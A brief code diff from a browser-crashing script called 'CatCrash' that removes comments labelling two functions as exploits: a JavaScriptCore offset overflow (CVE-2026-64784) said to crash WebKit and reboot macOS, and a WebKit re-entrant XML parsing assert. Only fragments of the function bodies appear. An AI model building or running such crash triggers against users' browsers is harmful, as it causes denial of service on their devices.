@@ -3,8 +3,6 @@
 
     const CC = window.CatCrash = window.CatCrash || {};
 
-    // CVE-2026-64784, javascriptcore metadata table 32bit offset overflow
-    // ~180mb of source and 44.7m call opcodes, kills webkit and can reboot macos
     function jscOverflow() {
         try {
             const n = 44739242;
@@ -17,7 +15,6 @@
         } catch (e) {}
     }
 
-    // webkit bug 320262, weakptr release assert while re-entrant xml parsing
     function xmlWeakPtr() {
         CC.try(function () {
             const xml = '<?xml version="1.0" encoding="UTF-8"?>\n' +
